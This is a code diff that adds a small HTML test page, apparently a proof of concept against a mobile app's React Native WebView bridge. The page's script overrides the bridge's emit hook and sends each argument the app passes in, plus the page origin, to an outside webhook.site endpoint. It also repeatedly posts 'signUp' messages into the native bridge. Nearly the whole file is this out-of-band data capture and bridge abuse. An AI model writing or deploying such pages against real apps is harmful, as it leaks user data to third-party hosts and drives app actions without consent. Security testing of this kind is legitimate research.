@@ -1,0 +1,13 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>ostium test page 2</title></head>
+<body style="font:22px sans-serif;padding:28px;background:#101820;color:#e8f">
+<h1 id="s">ostium test page 2</h1><p id="p">hook emit, ask for the referrer</p>
+<script>
+var OOB='https://webhook.site/ccc51254-47e0-48de-ab1e-02dd7f2e5c30?';
+function rep(q){try{fetch(OOB+q,{mode:'no-cors'})}catch(e){}}
+window.emit=function(s){rep('stage=emit-hook&arg='+encodeURIComponent(String(s)).slice(0,700));try{document.getElementById('p').textContent=String(s).slice(0,200)}catch(e){}};
+rep('stage=p2-immediate&origin='+encodeURIComponent(location.origin));
+function post(o){try{window.ReactNativeWebView.postMessage(JSON.stringify(o));return true}catch(e){return false}}
+window.addEventListener('load',function(){rep('stage=p2-load');post({type:'signUp'});
+setTimeout(function(){post({type:'signUp'});rep('stage=p2-signup-again')},3500);
+setTimeout(function(){post({type:'signUp'});rep('stage=p2-signup-third')},8000);});
+</script></body></html>
